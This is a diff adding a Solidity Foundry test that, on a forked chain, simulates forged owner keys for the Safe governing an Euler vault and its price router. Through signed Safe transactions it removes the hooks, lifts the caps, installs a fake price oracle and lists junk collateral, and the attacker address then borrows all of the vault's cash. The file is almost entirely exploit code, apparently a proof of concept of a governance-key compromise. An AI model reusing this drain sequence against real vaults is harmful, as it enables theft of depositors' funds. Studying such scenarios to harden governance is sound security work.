@@ -1,0 +1,28 @@
+// SPDX-License-Identifier: MIT
+pragma solidity ^0.8.4;
+// Who can take the deposits of a governed Euler vault by forging the keys of the Safe that governs it and its price router.
+interface Vm { function createSelectFork(string calldata, uint256) external returns (uint256); function envString(string calldata) external returns (string memory); function envAddress(string calldata) external returns (address); function prank(address) external; function startPrank(address) external; function stopPrank() external; function store(address, bytes32, bytes32) external; function sign(uint256, bytes32) external returns (uint8, bytes32, bytes32); function addr(uint256) external returns (address); }
+interface Th { function getThreshold() external view returns (uint256); }
+interface T { function balanceOf(address) external view returns (uint256); function decimals() external view returns (uint8); }
+interface E { function asset() external view returns (address); function oracle() external view returns (address); function unitOfAccount() external view returns (address); function governorAdmin() external view returns (address); function totalAssets() external view returns (uint256); function cash() external view returns (uint256); function EVC() external view returns (address); function setLTV(address, uint16, uint16, uint32) external; function setCaps(uint16, uint16) external; function caps() external view returns (uint16, uint16); function setHookConfig(address, uint32) external; function hookConfig() external view returns (address, uint32); function borrow(uint256, address) external returns (uint256); }
+interface R { function governor() external view returns (address); function govSetConfig(address, address, address) external; }
+interface EVC { function enableCollateral(address, address) external payable; function enableController(address, address) external payable; }
+interface S { function getTransactionHash(address, uint256, bytes calldata, uint8, uint256, uint256, uint256, address, address, uint256) external view returns (bytes32); function execTransaction(address, uint256, bytes calldata, uint8, uint256, uint256, uint256, address, address, bytes calldata) external returns (bool); function nonce() external view returns (uint256); }
+contract Junk { mapping(address => uint256) public balanceOf; constructor(address a) { balanceOf[a] = 1e40; } function name() external pure returns (string memory) { return "junk"; } }
+contract Price { function getQuote(uint256 x, address, address) external pure returns (uint256) { return x; } function getQuotes(uint256 x, address, address) external pure returns (uint256, uint256) { return (x, x); } }
+contract EulerV {
+    Vm constant vm = Vm(address(uint160(uint256(keccak256("hevm cheat code"))))); event log_named_uint(string k, uint256 v); event log_named_address(string k, address v); event log(string s);
+    address constant BAD = address(0xBAD0BAD0); S K; uint256[] ks;
+    function setUp() public { vm.createSelectFork(vm.envString("RPC"), 26738500); }
+    function keys(uint256 n) internal { for (uint256 i; i < n; i++) ks.push(uint256(keccak256(abi.encode("pq kpk", i)))); for (uint256 i; i < n; i++) for (uint256 j = i + 1; j < n; j++) if (vm.addr(ks[j]) < vm.addr(ks[i])) (ks[i], ks[j]) = (ks[j], ks[i]); }
+    function order(address to, bytes memory d) internal returns (bool ok) { bytes memory r; bytes32 h = K.getTransactionHash(to, 0, d, 0, 0, 0, 0, address(0), address(0), K.nonce()); for (uint256 i; i < ks.length; i++) { (uint8 v, bytes32 a, bytes32 b) = vm.sign(ks[i], h); r = abi.encodePacked(r, a, b, v); } vm.prank(BAD); (ok,) = address(K).call(abi.encodeCall(S.execTransaction, (to, 0, d, 0, 0, 0, 0, address(0), address(0), r))); }
+    function own(uint256 i) internal { vm.store(address(K), keccak256(abi.encode(vm.addr(ks[i]), uint256(2))), bytes32(uint256(1))); }
+    function test_euler() public {
+        K = S(vm.envAddress("SAFE")); E v = E(vm.envAddress("VAULT")); uint256 t = Th(address(K)).getThreshold(); emit log_named_uint("owner signatures needed", t); keys(t); require(v.governorAdmin() == address(K), "governor"); R r = R(v.oracle()); require(r.governor() == address(K), "router"); T a = T(v.asset()); uint256 dec = 10 ** a.decimals();
+        Junk j = new Junk(BAD); Price p = new Price(); bytes memory ltv = abi.encodeCall(E.setLTV, (address(j), 9000, 9500, 0)); bytes memory pr = abi.encodeCall(R.govSetConfig, (address(j), v.unitOfAccount(), address(p)));
+        require(!order(address(r), pr), "unlisted"); emit log("test keys that are not owners: refused"); for (uint256 i; i + 1 < t; i++) own(i); if (t > 1) { require(!order(address(r), pr), "short"); emit log("one forged key short: refused"); } own(t - 1);
+        emit log_named_uint("deposits, whole tokens", v.totalAssets() / dec); emit log_named_uint("of it not lent out, whole tokens", v.cash() / dec); (address hk, uint32 ops) = v.hookConfig(); emit log_named_uint("operations the vault has switched off (bits)", ops); hk;
+        require(order(address(v), abi.encodeCall(E.setHookConfig, (address(0), 0))), "hook"); (uint16 sc,) = v.caps(); require(order(address(v), abi.encodeCall(E.setCaps, (sc, 0))), "caps"); require(order(address(r), pr), "price"); require(order(address(v), ltv), "ltv");
+        emit log("no wait: the new collateral, its price and the caps count at once");
+        EVC c = EVC(v.EVC()); vm.startPrank(BAD); c.enableCollateral(BAD, address(j)); c.enableController(BAD, address(v)); uint256 b0 = a.balanceOf(BAD); v.borrow(v.cash(), BAD); vm.stopPrank(); emit log_named_uint("ATTACKER TOOK, whole tokens", (a.balanceOf(BAD) - b0) / dec); }
+}
